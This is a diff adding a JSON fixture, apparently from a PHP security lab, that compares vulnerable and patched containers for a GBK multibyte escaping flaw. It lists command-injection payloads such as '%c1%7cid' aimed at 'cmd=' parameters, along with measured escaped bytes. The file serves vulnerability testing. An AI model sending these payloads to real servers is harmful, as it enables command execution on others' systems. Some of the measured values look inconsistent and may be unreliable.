@@ -1,0 +1,184 @@
+{
+ "arms": {
+  "containers": {
+   "patched": "ff-php-128988-patched",
+   "vuln": "ff-php-128988-vuln"
+  },
+  "images": {
+   "patched": "php:8.4.29-apache",
+   "vuln": "php:8.4.26-apache"
+  },
+  "ports": {
+   "patched": 8141,
+   "vuln": 8140
+  }
+ },
+ "cve": "CVE-2026-128988",
+ "generated_by": "lab/php-128988/gen_store_entry.py",
+ "locale": "zh_CN.GBK",
+ "values": [
+  {
+   "id": "gbk-pipe-id",
+   "klass": "positive",
+   "measured": {
+    "patched_cmd_esc_hex": "c127275c7c6964",
+    "vuln_cmd_esc_hex": "c17c6964"
+   },
+   "serves": [
+    "/index.php?cmd=%c1%7cid",
+    "/shell.php?cmd=%c1%7cid"
+   ],
+   "value_hex": "c17c6964",
+   "value_pct": "%c1%7cid"
+  },
+  {
+   "id": "gbk-bs",
+   "klass": "positive",
+   "measured": {
+    "patched_cmd_esc_hex": "c127275c5c",
+    "vuln_cmd_esc_hex": "c15c"
+   },
+   "serves": [
+    "/index.php?cmd=%c1%5c",
+    "/shell.php?cmd=%c1%5c",
+    "/index.php?cmd=%C1%5C"
+   ],
+   "value_hex": "c15c",
+   "value_pct": "%c1%5c"
+  },
+  {
+   "id": "gbk-bs-id",
+   "klass": "positive",
+   "measured": {
+    "patched_cmd_esc_hex": "c127275c5c6964",
+    "vuln_cmd_esc_hex": "c15c6964"
+   },
+   "serves": [
+    "/index.php?cmd=%c1%5cid",
+    "/shell.php?cmd=%c1%5cid"
+   ],
+   "value_hex": "c15c6964",
+   "value_pct": "%c1%5cid"
+  },
+  {
+   "id": "gbk-tick-id",
+   "klass": "positive",
+   "measured": {
+    "patched_cmd_esc_hex": "c127275c606964",
+    "vuln_cmd_esc_hex": "c1606964"
+   },
+   "serves": [
+    "/index.php?cmd=%c1%60id",
+    "/shell.php?cmd=%c1%60id"
+   ],
+   "value_hex": "c1606964",
+   "value_pct": "%c1%60id"
+  },
+  {
+   "id": "gbk-tick-id2",
+   "klass": "positive",
+   "measured": {
+    "patched_cmd_esc_hex": "c127275c6069645c60",
+    "vuln_cmd_esc_hex": "c16069645c60"
+   },
+   "serves": [
+    "/index.php?cmd=%c1%60id%60",
+    "/shell.php?cmd=%c1%60id%60"
+   ],
+   "value_hex": "c160696460",
+   "value_pct": "%c1%60id%60"
+  },
+  {
+   "id": "utf8-as-gbk",
+   "klass": "positive",
+   "measured": {
+    "patched_cmd_esc_hex": "e38127275c5c",
+    "vuln_cmd_esc_hex": "e3815c5c"
+   },
+   "serves": [
+    "/index.php?cmd=%e3%81%5c",
+    "/shell.php?cmd=%e3%81%5c"
+   ],
+   "value_hex": "e3815c",
+   "value_pct": "%e3%81%5c"
+  },
+  {
+   "id": "gb2312-pipe",
+   "klass": "negative",
+   "measured": {
+    "patched_cmd_esc_hex": "5c7c",
+    "vuln_cmd_esc_hex": "5c7c"
+   },
+   "serves": [
+    "/index.php?cmd=%a1%7c"
+   ],
+   "value_hex": "a17c",
+   "value_pct": "%a1%7c"
+  },
+  {
+   "id": "gb2312-bs",
+   "klass": "negative",
+   "measured": {
+    "patched_cmd_esc_hex": "5c5c",
+    "vuln_cmd_esc_hex": "5c5c"
+   },
+   "serves": [
+    "/index.php?cmd=%a1%5c"
+   ],
+   "value_hex": "a15c",
+   "value_pct": "%a1%5c"
+  },
+  {
+   "id": "big5-bs",
+   "klass": "negative",
+   "measured": {
+    "patched_cmd_esc_hex": "5c5c",
+    "vuln_cmd_esc_hex": "5c5c"
+   },
+   "serves": [
+    "/index.php?cmd=%a4%5c"
+   ],
+   "value_hex": "a45c",
+   "value_pct": "%a4%5c"
+  },
+  {
+   "id": "id",
+   "klass": "negative",
+   "measured": {
+    "patched_cmd_esc_hex": "6964",
+    "vuln_cmd_esc_hex": "6964"
+   },
+   "serves": [
+    "/index.php?cmd=id"
+   ],
+   "value_hex": "6964",
+   "value_pct": "id"
+  },
+  {
+   "id": "gbk-semi",
+   "klass": "negative",
+   "measured": {
+    "patched_cmd_esc_hex": "5c3b",
+    "vuln_cmd_esc_hex": "5c3b"
+   },
+   "serves": [
+    "/index.php?cmd=%c1%3b"
+   ],
+   "value_hex": "c13b",
+   "value_pct": "%c1%3b"
+  },
+  {
+   "id": "gbk-nonmeta",
+   "klass": "negative",
+   "measured": {
+    "patched_cmd_esc_hex": "a4a2",
+    "vuln_cmd_esc_hex": "a4a2"
+   },
+   "serves": [
+    "/index.php?cmd=%a4%a2"
+   ],
+   "value_hex": "a4a2",
+   "value_pct": "%a4%a2"
+  }
+ ]
+}
